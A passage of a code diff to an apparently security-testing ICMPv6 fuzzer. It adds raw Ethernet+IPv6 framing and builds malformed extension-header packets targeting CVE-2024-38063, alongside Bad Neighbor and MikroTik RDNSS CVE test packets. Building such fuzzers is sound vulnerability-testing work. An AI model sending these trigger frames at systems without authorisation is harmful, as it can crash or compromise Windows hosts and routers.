@@ -21,7 +21,7 @@ import socket
 import struct
 from typing import List, Optional
 
-from boofuzz import Block, Byte, Checksum, DWord, Group, QWord, Request, Static, Word
+from boofuzz import Block, Byte, Checksum, DWord, Group, QWord, Request, Size, Static, Word
 
 from oida.fuzz.core.base_fuzzer import BaseFuzzer, RequestInfo
 from oida.fuzz.core.config import FuzzerConfig, ProtocolType
@@ -64,8 +64,8 @@ class ICMPv6Fuzzer(BaseFuzzer):
         },
         "dest_ip": {
             "type": str,
-            "default": "fe80::2",
-            "description": "Destination IPv6 address",
+            "default": "target_ip",
+            "description": "Destination/NDP target IPv6 address (defaults to the scan target)",
             "example": "ff02::1",
         },
         "hop_limit": {
@@ -120,6 +120,29 @@ class ICMPv6Fuzzer(BaseFuzzer):
             "description": "Enable CVE-specific attack tests (Bad Neighbor, RDNSS overflow)",
             "example": "true",
         },
+        "include_ethernet": {
+            "type": bool,
+            "default": False,
+            "description": "Send full Ethernet+IPv6 frames over AF_PACKET (needs -O interface) "
+            "instead of an IPPROTO_ICMPV6 socket. Required for CVE-2024-38063 (needs real IPv6 "
+            "extension headers) and for ICMPv6_Corrupted_Checksum's bad checksum to actually "
+            "reach the wire -- the kernel builds the IPv6 header and rewrites the ICMPv6 "
+            "checksum on an ICMPv6 socket (see e3f5903b)",
+            "example": "true",
+        },
+        "source_mac": {
+            "type": str,
+            "default": "00:11:22:33:44:55",
+            "description": "Source MAC address (include_ethernet=true only)",
+            "example": "aa:bb:cc:dd:ee:ff",
+        },
+        "dest_mac": {
+            "type": str,
+            "default": "33:33:00:00:00:01",
+            "description": "Destination MAC address (include_ethernet=true only; default is the "
+            "IPv6 all-nodes multicast MAC)",
+            "example": "00:00:00:00:00:01",
+        },
     }
 
     # Use ping monitor for ICMPv6 - TCP socket monitor doesn't make sense for layer 3 protocols
@@ -161,7 +184,10 @@ class ICMPv6Fuzzer(BaseFuzzer):
                 "ICMPv6_Bad_Neighbor", "Windows Bad Neighbor attack (CVE-2020-16898)", "cve"
             ),
             RequestInfo(
-                "ICMPv6_Windows_IPv6_RCE", "Windows IPv6 RCE patterns (CVE-2024-38063)", "cve"
+                "ICMPv6_Windows_IPv6_RCE",
+                "Windows IPv6 RCE patterns (CVE-2024-38063); only connected with "
+                "--opt include_ethernet=true, since it needs real IPv6 extension headers",
+                "cve",
             ),
             RequestInfo("ICMPv6_MikroTik_RDNSS", "MikroTik RDNSS overflow (CVE-2023-32154)", "cve"),
             # Phase 4: Boundary attacks (5m-10m)
@@ -200,9 +226,14 @@ class ICMPv6Fuzzer(BaseFuzzer):
         ]
 
     def __init__(self, config: FuzzerConfig, connection_factory=None):
-        # ICMPv6 uses IPPROTO_ICMPV6 socket - kernel handles IPv6 header and checksum
-        # This allows us to send just ICMPv6 packets without constructing IPv6 headers
-        config.protocol_type = ProtocolType.ICMPV6
+        # Default: IPPROTO_ICMPV6 socket - kernel handles the IPv6 header and
+        # always rewrites the ICMPv6 checksum (RFC 3542 s3.1). include_ethernet=true
+        # switches to AF_PACKET (RAW_L2): every connected request then carries a
+        # real Ethernet II + IPv6 header (+ extension headers where built), so
+        # CVE-2024-38063's extension-header patterns and ICMPv6_Corrupted_Checksum's
+        # bad checksum actually reach the wire (see e3f5903b).
+        include_ethernet = config.get_option("include_ethernet", False)
+        config.protocol_type = ProtocolType.RAW_L2 if include_ethernet else ProtocolType.ICMPV6
         super().__init__(config, connection_factory)
 
     def _ipv6_to_bytes(self, ipv6_string):
@@ -241,7 +272,14 @@ class ICMPv6Fuzzer(BaseFuzzer):
         data = bytes(data)  # coerces list/tuple/bytearray/bytes uniformly
 
         source_ip = self._ipv6_to_bytes(self.config.get_option("source_ip", "fe80::1"))
-        dest_ip = self._ipv6_to_bytes(self.config.get_option("dest_ip", "fe80::2"))
+        # Must default the same way _define_protocol's own `dest_ip` local does
+        # (the scan target, not a fixed placeholder): the IPv6 header built in
+        # framed mode carries that same dest_ip in its Dest_IP field, and a
+        # mismatched pseudo-header dest address renders a checksum the real
+        # Dest_IP field never actually matches. Harmless in kernel mode (the
+        # kernel overwrites this value regardless), but framed mode puts it on
+        # the wire verbatim.
+        dest_ip = self._ipv6_to_bytes(self.config.get_option("dest_ip", self.config.target_ip))
 
         checksum_int = self._calculate_icmpv6_checksum(source_ip, dest_ip, data)
         return checksum_int.to_bytes(2, byteorder="big")
@@ -250,6 +288,118 @@ class ICMPv6Fuzzer(BaseFuzzer):
         """Convert MAC address string to bytes"""
         parts = mac_string.replace(":", "").replace("-", "")
         return bytes.fromhex(parts)
+
+    def _create_ipv6_header_bytes(self, source_ip, dest_ip, payload_length, next_header, hop_limit):
+        """Raw fixed IPv6 header (RFC 8200 s3): Version/Traffic Class/Flow
+        Label, Payload Length, Next Header, Hop Limit, Source, Destination.
+        For hand-packed frames built outside boofuzz Block primitives (see
+        _build_cve_windows_ipv6_rce)."""
+        return struct.pack(
+            ">IHBB16s16s",
+            0x60000000,
+            payload_length,
+            next_header,
+            hop_limit,
+            self._ipv6_to_bytes(source_ip),
+            self._ipv6_to_bytes(dest_ip),
+        )
+
+    def _icmpv6_with_real_checksum(self, message, source_ip, dest_ip):
+        """Patch bytes[2:4] of a raw ICMPv6 message with its real RFC 8200
+        s8.1 pseudo-header checksum (Next Header 58, regardless of what
+        extension headers precede it on the wire -- the pseudo-header always
+        uses the upper-layer protocol number, never an extension header's).
+        For hand-packed frames built outside boofuzz's Checksum primitive."""
+        msg = bytearray(message)
+        msg[2:4] = b"\x00\x00"
+        source = self._ipv6_to_bytes(source_ip)
+        dest = self._ipv6_to_bytes(dest_ip)
+        checksum = self._calculate_icmpv6_checksum(source, dest, bytes(msg))
+        msg[2:4] = checksum.to_bytes(2, byteorder="big")
+        return bytes(msg)
+
+    def _build_cve_windows_ipv6_rce(self, source_ip, dest_ip, hop_limit, source_mac, dest_mac):
+        """CVE-2024-38063 (Windows IPv6 RCE, CVSS 9.8): framed-mode only.
+
+        e3f5903b removed this request's connection because, on the
+        IPPROTO_ICMPV6 socket, its extension-header byte patterns were only
+        ever ICMPv6 body bytes (the kernel sets Next Header=58 itself). This
+        rebuilds the same four patterns as real, wire-accurate IPv6
+        extension headers -- Hop-by-Hop Options, Destination Options, and a
+        Fragment header -- each chained by Next Header to Next Header=58
+        (ICMPv6), plus one packet chaining all three. Public analysis
+        describes the trigger class as malformed/fragmented Destination
+        Options processing; this does not invent anything past that or past
+        what the pre-e3f5903b request already encoded (an oversized PadN
+        option whose declared length overruns its header's declared
+        length, and a non-8-byte-aligned fragment offset).
+        """
+        eth_hdr = (
+            self._mac_to_bytes(dest_mac)
+            + self._mac_to_bytes(source_mac)
+            + struct.pack(">H", 0x86DD)
+        )
+
+        icmpv6_msg = self._icmpv6_with_real_checksum(
+            # Echo Request; Identifier/Sequence spell out the CVE for pcap triage.
+            struct.pack(">BBHHH", 128, 0, 0, 0x4038, 0x0638) + b"CVE-2024-38063",
+            source_ip,
+            dest_ip,
+        )
+
+        def hop_by_hop(next_header):
+            # Hdr Ext Len=0 declares an 8-byte header (RFC 8200 s4.3): 2
+            # fixed bytes (Next Header, Hdr Ext Len) + 6 bytes of options.
+            # The PadN option (Type=1) here declares Option Data Len=20, so
+            # its own declared end (2-byte option header + 20 data bytes =
+            # 22 bytes) overruns the 6 remaining declared header bytes by
+            # 16 -- only 4 zero data bytes actually follow before Next
+            # Header's data (the ICMPv6 message) begins. This is the actual
+            # oversized-PadN overrun the docstring above describes; the
+            # prior version here (Option Data Len=4, matching the 4 data
+            # bytes present) was a well-formed PadN and did not overrun
+            # anything.
+            return (
+                struct.pack(">BB", next_header, 0) + struct.pack(">BB", 1, 20) + b"\x00\x00\x00\x00"
+            )
+
+        def destination_options(next_header):
+            # Same overrun as hop_by_hop, in a Destination Options header
+            # (RFC 8200 s4.6): option Type 0x3c (unrecognized -- its
+            # high-order two bits select "skip" on an unrecognized target,
+            # which does not change how the length is parsed) declares
+            # Option Data Len=20 against only 4 actual data bytes before the
+            # declared 8-byte header boundary ends.
+            return (
+                struct.pack(">BB", next_header, 0)
+                + struct.pack(">BB", 0x3C, 20)
+                + b"\x00\x00\x00\x00"
+            )
+
+        def fragment(next_header):
+            # M=1 (more fragments), fragment offset not 8-byte aligned.
+            return struct.pack(">BBHI", next_header, 0, 0xFFF9, 0xDEADBEEF)
+
+        # (first Next Header on the IPv6 header, extension header bytes)
+        variants = [
+            (0, hop_by_hop(58)),  # Hop-by-Hop Options -> ICMPv6
+            (60, destination_options(58)),  # Destination Options -> ICMPv6
+            (44, fragment(58)),  # Fragment -> ICMPv6
+            (0, hop_by_hop(60) + destination_options(44) + fragment(58)),  # chained
+        ]
+
+        frames = []
+        for first_next_header, ext_headers in variants:
+            payload = ext_headers + icmpv6_msg
+            ipv6_hdr = self._create_ipv6_header_bytes(
+                source_ip, dest_ip, len(payload), first_next_header, hop_limit
+            )
+            frames.append(eth_hdr + ipv6_hdr + payload)
+
+        return Request(
+            "ICMPv6_Windows_IPv6_RCE",
+            children=(Group("cve_2024_38063_patterns", values=frames, fuzzable=True),),
+        )
 
     def _define_protocol(self):
         """Define ICMPv6 protocol structure with optimized test ordering
@@ -263,12 +413,145 @@ class ICMPv6Fuzzer(BaseFuzzer):
         """
         # Get protocol options
         source_ip = self.config.get_option("source_ip", "fe80::1")
-        dest_ip = self.config.get_option("dest_ip", "fe80::2")
+        # dest_ip doubles as the NS/Redirect/Parasite "target address" field
+        # (see uses below), which must identify the scanned device or NDP
+        # silently ignores the packet (RFC 4861 s7.2.3). Default it to the
+        # actual scan target instead of the fe80::2 placeholder so that
+        # default-options runs still reach the target; --opt dest_ip=<addr>
+        # still overrides it explicitly.
+        dest_ip = self.config.get_option("dest_ip", self.config.target_ip)
         include_options = self.config.get_option("include_options", True)
         mld_version = self.config.get_option("mld_version", 2)
         attack_mode = self.config.get_option("attack_mode", "normal")
         target_mac = self.config.get_option("target_mac", "00:11:22:33:44:55")
         enable_cve_tests = self.config.get_option("enable_cve_tests", True)
+        include_ethernet = self.config.get_option("include_ethernet", False)
+        source_mac = self.config.get_option("source_mac", "00:11:22:33:44:55")
+        dest_mac = self.config.get_option("dest_mac", "33:33:00:00:00:01")
+        hop_limit_opt = int(self.config.get_option("hop_limit", 255))
+
+        def eth(fuzzable=False):
+            """Ethernet II header (EtherType 0x86DD) for include_ethernet=true,
+            else nothing. Mirrors ipv4.py's eth(): every request must carry it
+            in framed mode since the buffer goes out over AF_PACKET (RAW_L2)
+            as a complete frame."""
+            if not include_ethernet:
+                return Static("Ethernet_Absent", "")
+            return Block(
+                "Ethernet_Header",
+                children=(
+                    SmartBytes("Dest_MAC", self._mac_to_bytes(dest_mac), size=6, fuzzable=fuzzable),
+                    SmartBytes(
+                        "Source_MAC", self._mac_to_bytes(source_mac), size=6, fuzzable=fuzzable
+                    ),
+                    Word("EtherType", 0x86DD, endian=">", fuzzable=fuzzable),
+                ),
+            )
+
+        def ipv6_header(next_header, payload_block_name, fuzzable=False):
+            """RFC 8200 fixed IPv6 header for include_ethernet=true, else
+            nothing (the kernel builds it on the ICMPV6 socket instead).
+            Payload_Length is a Size over `payload_block_name`: everything
+            after this 40-byte header (extension headers + the ICMPv6
+            message)."""
+            if not include_ethernet:
+                return Static("IPv6_Header_Absent", "")
+            return Block(
+                "IPv6_Header",
+                children=(
+                    DWord("Version_TC_FlowLabel", 0x60000000, endian=">", fuzzable=fuzzable),
+                    Size(
+                        "Payload_Length",
+                        block_name=payload_block_name,
+                        length=2,
+                        endian=">",
+                        inclusive=False,
+                        fuzzable=False,
+                    ),
+                    Byte("Next_Header", next_header, fuzzable=fuzzable),
+                    Byte("Hop_Limit", hop_limit_opt, fuzzable=fuzzable),
+                    SmartBytes(
+                        "Source_IP", self._ipv6_to_bytes(source_ip), size=16, fuzzable=fuzzable
+                    ),
+                    SmartBytes("Dest_IP", self._ipv6_to_bytes(dest_ip), size=16, fuzzable=fuzzable),
+                ),
+            )
+
+        def _retarget_header_checksums(items, parent_block_name=None):
+            """Recursively retarget every Checksum("...", block_name=<its own
+            enclosing block's name>, ...) found under `items` to
+            block_name="ICMPv6_PDU".
+
+            Each message's Checksum already self-references its own enclosing
+            block (it sits inside Block("<name>", ...) and targets that same
+            "<name>"): boofuzz's Checksum._render_block sets a recursion guard
+            while it renders the target block, so when that render reaches
+            the Checksum primitive's own encode() a second time, it returns a
+            zero placeholder instead of recursing forever
+            (boofuzz/blocks/checksum.py's @_may_recurse on _render_block;
+            verified directly against the installed boofuzz package, not
+            assumed). That means retargeting to the wrapping "ICMPv6_PDU"
+            block (header + any trailing Data/Options block) is exactly the
+            same mechanism, just over a larger, correctly RFC 4443 s2.3 /
+            RFC 8200 s8.1-scoped span: the whole ICMPv6 message, checksum
+            field zeroed, instead of only the fixed header fields. Needed
+            because framed mode has no kernel to recompute this checksum
+            (kernel-mode Requests, returned as-is by wire() above, keep the
+            narrower self-reference -- harmless there, since the kernel
+            rewrites the field regardless of what boofuzz computed).
+
+            The self-reference is detected structurally (block_name equal to
+            the immediately enclosing Block's own name), not by a fixed
+            literal: messages other than the plain ICMPv6_Header ones (e.g.
+            RA_Header, RA_Header_BadNeighbor, PTB_Header) reference their own
+            differently-named enclosing block the same way and need the same
+            widening.
+            """
+            for item in items:
+                if (
+                    isinstance(item, Checksum)
+                    and parent_block_name is not None
+                    and item._block_name == parent_block_name
+                ):
+                    item._block_name = "ICMPv6_PDU"
+                item_stack = getattr(item, "stack", None)
+                if item_stack is not None:
+                    _retarget_header_checksums(
+                        item_stack, parent_block_name=getattr(item, "name", None)
+                    )
+
+        def wire(msg_request):
+            """Reparent an already-built ICMPv6 message Request under a real
+            Ethernet II + IPv6 header for AF_PACKET framed mode
+            (include_ethernet=true), so the whole thing is one wire-accurate
+            frame instead of an ICMPv6-only buffer handed to the kernel. The
+            message's own internal structure -- including its Checksum
+            primitive, where it has one -- is reused: its child blocks are
+            reparented onto the new wrapping Request (boofuzz's
+            Request._initialize_children walks object references, not a
+            serialized copy, so this is a structural move, not a rebuild),
+            and any Checksum whose scope was only the fixed header fields is
+            widened to cover the whole message (see
+            _retarget_header_checksums) -- framed mode has no kernel to
+            recompute a checksum that would otherwise exclude a trailing
+            Data/Options block, and real stacks drop a packet whose checksum
+            does not verify. Requests with no such Checksum primitive (raw
+            Group byte patterns, or ICMPv6_Corrupted_Checksum's deliberately
+            bad static values) are untouched, so corruption is preserved.
+            No-op (returns msg_request unchanged) in the default kernel
+            ICMPV6-socket mode.
+            """
+            if not include_ethernet:
+                return msg_request
+            _retarget_header_checksums(msg_request.stack)
+            return Request(
+                msg_request.name,
+                children=(
+                    eth(),
+                    ipv6_header(58, "ICMPv6_PDU"),
+                    Block("ICMPv6_PDU", children=tuple(msg_request.stack)),
+                ),
+            )
 
         # ============================================================
         # PHASE 1: QUICK COVERAGE (~30 seconds)
@@ -337,7 +620,19 @@ class ICMPv6Fuzzer(BaseFuzzer):
                     children=(
                         Byte("Type", 134, fuzzable=False),  # Router Advertisement
                         Byte("Code", 0, fuzzable=False),
-                        Word("Checksum", 0, endian=">", fuzzable=False),  # Will be recalculated
+                        # Real Checksum primitive (not a static placeholder): in kernel
+                        # mode the kernel overwrites this regardless, but framed mode
+                        # (include_ethernet=true) has no kernel step to fix up a 0x0000
+                        # literal, and wire()'s _retarget_header_checksums widens this
+                        # self-reference to cover the trailing RDNSS_Option too.
+                        Checksum(
+                            "Checksum",
+                            block_name="RA_Header",
+                            algorithm=self._icmpv6_checksum_wrapper,
+                            length=2,
+                            endian=">",
+                            fuzzable=False,
+                        ),
                         Byte("Cur_Hop_Limit", 64, fuzzable=False),
                         Byte("Flags", 0, fuzzable=False),
                         Word("Router_Lifetime", 1800, endian=">", fuzzable=False),
@@ -510,7 +805,16 @@ class ICMPv6Fuzzer(BaseFuzzer):
                         children=(
                             Byte("Type", 134, fuzzable=False),
                             Byte("Code", 0, fuzzable=False),
-                            Word("Checksum", 0, endian=">", fuzzable=False),
+                            # Real Checksum primitive: see the matching comment on
+                            # ICMPv6_RDNSS_Overflow's RA_Header above.
+                            Checksum(
+                                "Checksum",
+                                block_name="RA_Header_BadNeighbor",
+                                algorithm=self._icmpv6_checksum_wrapper,
+                                length=2,
+                                endian=">",
+                                fuzzable=False,
+                            ),
                             Byte("Cur_Hop_Limit", 64, fuzzable=False),
                             Byte("Flags", 0x08, fuzzable=True),  # Home agent flag
                             Word("Router_Lifetime", 1800, endian=">", fuzzable=False),
@@ -533,24 +837,16 @@ class ICMPv6Fuzzer(BaseFuzzer):
                 ),
             )
 
-            # CVE-2024-38063 Windows IPv6 RCE patterns
-            windows_ipv6_rce = Request(
-                "ICMPv6_Windows_IPv6_RCE",
-                children=(
-                    Group(
-                        "cve_2024_38063_patterns",
-                        values=[
-                            # Fragmented ICMPv6 with extension headers
-                            b"\x80\x00\x00\x00" + b"\x00" * 8 + b"\x3c" * 64,  # AH header pattern
-                            # Routing header type 0 (deprecated, often triggers bugs)
-                            b"\x80\x00\x00\x00" + b"\x2b\x00" + b"\x00" * 62,
-                            # Hop-by-hop with padding
-                            b"\x80\x00\x00\x00" + b"\x00\x00\x01\x00" * 16,
-                            # Destination options overflow
-                            b"\x80\x00\x00\x00" + b"\x3c\x01\x04\x00" * 32,
-                        ],
-                    ),
-                ),
+            # CVE-2024-38063 (ICMPv6_Windows_IPv6_RCE): real IPv6 extension
+            # headers, only buildable (and only connected) in framed mode --
+            # see _build_cve_windows_ipv6_rce and the gate where requests are
+            # connected.
+            windows_ipv6_rce = (
+                self._build_cve_windows_ipv6_rce(
+                    source_ip, dest_ip, hop_limit_opt, source_mac, dest_mac
+                )
+                if include_ethernet
+                else None
             )
 
             # CVE-2023-32154 MikroTik RDNSS overflow
@@ -562,7 +858,16 @@ class ICMPv6Fuzzer(BaseFuzzer):
                         children=(
                             Byte("Type", 134, fuzzable=False),
                             Byte("Code", 0, fuzzable=False),
-                            Word("Checksum", 0, endian=">", fuzzable=False),
+                            # Real Checksum primitive: see the matching comment on
+                            # ICMPv6_RDNSS_Overflow's RA_Header above.
+                            Checksum(
+                                "Checksum",
+                                block_name="RA_MikroTik",
+                                algorithm=self._icmpv6_checksum_wrapper,
+                                length=2,
+                                endian=">",
+                                fuzzable=False,
+                            ),
                             Byte("Cur_Hop_Limit", 64, fuzzable=False),
                             Byte("Flags", 0, fuzzable=False),
                             Word("Router_Lifetime", 1800, endian=">", fuzzable=False),
@@ -604,49 +909,65 @@ class ICMPv6Fuzzer(BaseFuzzer):
         # ============================================================
 
         # Type field boundary testing
+        #
+        # These Group values are complete raw ICMPv6 messages (not boofuzz
+        # Checksum-primitive Blocks), so the checksum field (bytes[2:4]) has
+        # to be patched in at build time with _icmpv6_with_real_checksum,
+        # same as _build_cve_windows_ipv6_rce's hand-packed frames -- a
+        # literal 0x0000 here is only ever harmless on the kernel
+        # IPPROTO_ICMPV6 socket (which overwrites it regardless); framed
+        # mode (include_ethernet=true) puts these bytes on the wire verbatim
+        # and a real RFC4443-compliant target drops an invalid checksum.
         type_boundary = Request(
             "ICMPv6_Type_Boundary",
             children=(
                 Group(
                     "type_values",
                     values=[
-                        # Error message boundaries
-                        bytes([0]) + b"\x00" * 51,  # Below error range
-                        bytes([1]) + b"\x00" * 51,  # First error type
-                        bytes([4]) + b"\x00" * 51,  # Last error type
-                        bytes([5]) + b"\x00" * 51,  # After error range (invalid)
-                        # Reserved/unassigned ranges
-                        bytes([100]) + b"\x00" * 51,  # Unassigned
-                        bytes([127]) + b"\x00" * 51,  # End of error range
-                        bytes([128]) + b"\x00" * 11,  # First informational
-                        bytes([200]) + b"\x00" * 51,  # Experimental
-                        bytes([254]) + b"\x00" * 51,  # Reserved
-                        bytes([255]) + b"\x00" * 51,  # Reserved max
+                        self._icmpv6_with_real_checksum(value, source_ip, dest_ip)
+                        for value in (
+                            # Error message boundaries
+                            bytes([0]) + b"\x00" * 51,  # Below error range
+                            bytes([1]) + b"\x00" * 51,  # First error type
+                            bytes([4]) + b"\x00" * 51,  # Last error type
+                            bytes([5]) + b"\x00" * 51,  # After error range (invalid)
+                            # Reserved/unassigned ranges
+                            bytes([100]) + b"\x00" * 51,  # Unassigned
+                            bytes([127]) + b"\x00" * 51,  # End of error range
+                            bytes([128]) + b"\x00" * 11,  # First informational
+                            bytes([200]) + b"\x00" * 51,  # Experimental
+                            bytes([254]) + b"\x00" * 51,  # Reserved
+                            bytes([255]) + b"\x00" * 51,  # Reserved max
+                        )
                     ],
                 ),
             ),
         )
 
         # Code field boundary testing (for each major type)
+        # See the checksum note on ICMPv6_Type_Boundary above.
         code_boundary = Request(
             "ICMPv6_Code_Boundary",
             children=(
                 Group(
                     "code_values",
                     values=[
-                        # Dest Unreachable codes (0-7 valid)
-                        b"\x01\x00" + b"\x00" * 50,  # Code 0
-                        b"\x01\x06" + b"\x00" * 50,  # Code 6 (last valid)
-                        b"\x01\x07" + b"\x00" * 50,  # Code 7 (invalid)
-                        b"\x01\xff" + b"\x00" * 50,  # Code 255
-                        # Time Exceeded codes (0-1 valid)
-                        b"\x03\x00" + b"\x00" * 50,  # Code 0
-                        b"\x03\x01" + b"\x00" * 50,  # Code 1
-                        b"\x03\x02" + b"\x00" * 50,  # Code 2 (invalid)
-                        # Parameter Problem codes (0-3 valid)
-                        b"\x04\x00" + b"\x00" * 50,  # Code 0
-                        b"\x04\x03" + b"\x00" * 50,  # Code 3
-                        b"\x04\x04" + b"\x00" * 50,  # Code 4 (invalid)
+                        self._icmpv6_with_real_checksum(value, source_ip, dest_ip)
+                        for value in (
+                            # Dest Unreachable codes (0-7 valid)
+                            b"\x01\x00" + b"\x00" * 50,  # Code 0
+                            b"\x01\x06" + b"\x00" * 50,  # Code 6 (last valid)
+                            b"\x01\x07" + b"\x00" * 50,  # Code 7 (invalid)
+                            b"\x01\xff" + b"\x00" * 50,  # Code 255
+                            # Time Exceeded codes (0-1 valid)
+                            b"\x03\x00" + b"\x00" * 50,  # Code 0
+                            b"\x03\x01" + b"\x00" * 50,  # Code 1
+                            b"\x03\x02" + b"\x00" * 50,  # Code 2 (invalid)
+                            # Parameter Problem codes (0-3 valid)
+                            b"\x04\x00" + b"\x00" * 50,  # Code 0
+                            b"\x04\x03" + b"\x00" * 50,  # Code 3
+                            b"\x04\x04" + b"\x00" * 50,  # Code 4 (invalid)
+                        )
                     ],
                 ),
             ),
@@ -661,7 +982,16 @@ class ICMPv6Fuzzer(BaseFuzzer):
                     children=(
                         Byte("Type", 2, fuzzable=False),
                         Byte("Code", 0, fuzzable=False),
-                        Word("Checksum", 0, endian=">", fuzzable=False),
+                        # Real Checksum primitive: see the matching comment on
+                        # ICMPv6_RDNSS_Overflow's RA_Header above.
+                        Checksum(
+                            "Checksum",
+                            block_name="PTB_Header",
+                            algorithm=self._icmpv6_checksum_wrapper,
+                            length=2,
+                            endian=">",
+                            fuzzable=False,
+                        ),
                         Group(
                             "MTU_Values",
                             values=[
@@ -694,7 +1024,16 @@ class ICMPv6Fuzzer(BaseFuzzer):
                     children=(
                         Byte("Type", 134, fuzzable=False),  # Router Advertisement
                         Byte("Code", 0, fuzzable=False),
-                        Word("Checksum", 0, endian=">", fuzzable=False),
+                        # Real Checksum primitive: see the matching comment on
+                        # ICMPv6_RDNSS_Overflow's RA_Header above.
+                        Checksum(
+                            "Checksum",
+                            block_name="RA_HopLimit_Header",
+                            algorithm=self._icmpv6_checksum_wrapper,
+                            length=2,
+                            endian=">",
+                            fuzzable=False,
+                        ),
                         Group(
                             "Cur_Hop_Limit_Values",
                             values=[
@@ -727,7 +1066,16 @@ class ICMPv6Fuzzer(BaseFuzzer):
                     children=(
                         Byte("Type", 134, fuzzable=False),
                         Byte("Code", 0, fuzzable=False),
-                        Word("Checksum", 0, endian=">", fuzzable=False),
+                        # Real Checksum primitive: see the matching comment on
+                        # ICMPv6_RDNSS_Overflow's RA_Header above.
+                        Checksum(
+                            "Checksum",
+                            block_name="RA_Prefix_Header",
+                            algorithm=self._icmpv6_checksum_wrapper,
+                            length=2,
+                            endian=">",
+                            fuzzable=False,
+                        ),
                         Byte("Cur_Hop_Limit", 64, fuzzable=False),
                         Byte("Flags", 0, fuzzable=False),
                         Word("Router_Lifetime", 1800, endian=">", fuzzable=False),
@@ -995,7 +1343,7 @@ class ICMPv6Fuzzer(BaseFuzzer):
                     ),
                 )
                 if mld_version == 2
-                else Static("", ""),
+                else Static("Payload_Empty_MLD_Query", ""),
             ),
         )
 
@@ -1073,7 +1421,7 @@ class ICMPv6Fuzzer(BaseFuzzer):
                     ),
                 )
                 if include_options
-                else Static("", ""),
+                else Static("Payload_Empty_Router_Solicitation", ""),
             ),
         )
 
@@ -1148,7 +1496,7 @@ class ICMPv6Fuzzer(BaseFuzzer):
                     ),
                 )
                 if include_options
-                else Static("", ""),
+                else Static("Payload_Empty_Router_Advertisement", ""),
             ),
         )
 
@@ -1185,7 +1533,7 @@ class ICMPv6Fuzzer(BaseFuzzer):
                     ),
                 )
                 if include_options
-                else Static("", ""),
+                else Static("Payload_Empty_Neighbor_Solicitation", ""),
             ),
         )
 
@@ -1223,7 +1571,7 @@ class ICMPv6Fuzzer(BaseFuzzer):
                     ),
                 )
                 if include_options
-                else Static("", ""),
+                else Static("Payload_Empty_Neighbor_Advertisement", ""),
             ),
         )
 
@@ -1293,7 +1641,7 @@ class ICMPv6Fuzzer(BaseFuzzer):
                     ),
                 )
                 if include_options
-                else Static("", ""),
+                else Static("Payload_Empty_Redirect", ""),
             ),
         )
 
@@ -1394,7 +1742,7 @@ class ICMPv6Fuzzer(BaseFuzzer):
                     ),
                 )
                 if include_options
-                else Static("", ""),
+                else Static("Payload_Empty_CPS", ""),
             ),
         )
 
@@ -1672,120 +2020,141 @@ class ICMPv6Fuzzer(BaseFuzzer):
         # Phase 5: Standard messages + THC-IPv6 attacks (10m+)
         # ============================================================
 
+        # NOTE: every self.session.connect() below goes through wire(), which
+        # in the default kernel mode (include_ethernet=false) is a no-op, and
+        # in framed mode (include_ethernet=true) reparents the request under
+        # a real Ethernet II + IPv6 header so it is one wire-accurate frame.
+
         # === PHASE 1: Quick Coverage ===
         # Touches all ICMPv6 types once for rapid breadth coverage
         if self.is_request_enabled("ICMPv6_Quick_Coverage"):
-            self.session.connect(quick_coverage)
+            self.session.connect(wire(quick_coverage))
 
         # === PHASE 2: High-crash tests ===
         # RDNSS overflow, option length attacks, malformed packets
         if self.is_request_enabled("ICMPv6_RDNSS_Overflow"):
-            self.session.connect(rdnss_overflow)
+            self.session.connect(wire(rdnss_overflow))
         if self.is_request_enabled("ICMPv6_Option_Length_Attack"):
-            self.session.connect(option_length_attack)
+            self.session.connect(wire(option_length_attack))
         if self.is_request_enabled("ICMPv6_Malformed"):
-            self.session.connect(malformed_icmpv6)
+            self.session.connect(wire(malformed_icmpv6))
         if self.is_request_enabled("ICMPv6_Corrupted_Checksum"):
-            self.session.connect(corrupted_checksum)
+            # wire() does not touch the message's bytes, so the deliberately
+            # bad checksum bytes below survive unchanged in framed mode
+            # (unlike the kernel-socket mode docstring on this request).
+            self.session.connect(wire(corrupted_checksum))
 
         # === PHASE 3: CVE-targeted tests ===
         if enable_cve_tests:
             if self.is_request_enabled("ICMPv6_Bad_Neighbor"):
-                self.session.connect(bad_neighbor)
-            if self.is_request_enabled("ICMPv6_Windows_IPv6_RCE"):
-                self.session.connect(windows_ipv6_rce)
+                self.session.connect(wire(bad_neighbor))
+            if include_ethernet:
+                if self.is_request_enabled("ICMPv6_Windows_IPv6_RCE"):
+                    self.session.connect(windows_ipv6_rce)
+            else:
+                # ICMPv6_Windows_IPv6_RCE (CVE-2024-38063) is not connected:
+                # its patterns are IPv6 extension headers (hop-by-hop,
+                # destination options, fragment). On an IPPROTO_ICMPV6 socket
+                # the kernel sets Next Header=58 and these bytes would be
+                # ICMPv6 body data, so it would not test the CVE. Needs
+                # --opt include_ethernet=true (full Ethernet+IPv6 frame
+                # transport).
+                self.log.info(
+                    "CVE-2024-38063 extension-header patterns are not run: the ICMPv6 socket "
+                    "cannot emit real IPv6 extension headers (use --opt include_ethernet=true)"
+                )
             if self.is_request_enabled("ICMPv6_MikroTik_RDNSS"):
-                self.session.connect(mikrotik_rdnss)
+                self.session.connect(wire(mikrotik_rdnss))
 
         # === PHASE 4: Boundary attacks ===
         if self.is_request_enabled("ICMPv6_Type_Boundary"):
-            self.session.connect(type_boundary)
+            self.session.connect(wire(type_boundary))
         if self.is_request_enabled("ICMPv6_Code_Boundary"):
-            self.session.connect(code_boundary)
+            self.session.connect(wire(code_boundary))
         if self.is_request_enabled("ICMPv6_Hop_Limit_Boundary"):
-            self.session.connect(hop_limit_boundary)
+            self.session.connect(wire(hop_limit_boundary))
         if self.is_request_enabled("ICMPv6_MTU_Boundary"):
-            self.session.connect(mtu_boundary)
+            self.session.connect(wire(mtu_boundary))
         if self.is_request_enabled("ICMPv6_Prefix_Boundary"):
-            self.session.connect(prefix_boundary)
+            self.session.connect(wire(prefix_boundary))
 
         # === PHASE 5: Standard messages with full mutation ===
         if attack_mode == "normal":
             # Error messages
             if self.is_request_enabled("ICMPv6_Dest_Unreachable"):
-                self.session.connect(dest_unreachable)
+                self.session.connect(wire(dest_unreachable))
             if self.is_request_enabled("ICMPv6_Packet_Too_Big"):
-                self.session.connect(packet_too_big)
+                self.session.connect(wire(packet_too_big))
             if self.is_request_enabled("ICMPv6_Time_Exceeded"):
-                self.session.connect(time_exceeded)
+                self.session.connect(wire(time_exceeded))
             if self.is_request_enabled("ICMPv6_Parameter_Problem"):
-                self.session.connect(param_problem)
+                self.session.connect(wire(param_problem))
 
             # Informational
             if self.is_request_enabled("ICMPv6_Echo_Request"):
-                self.session.connect(echo_request)
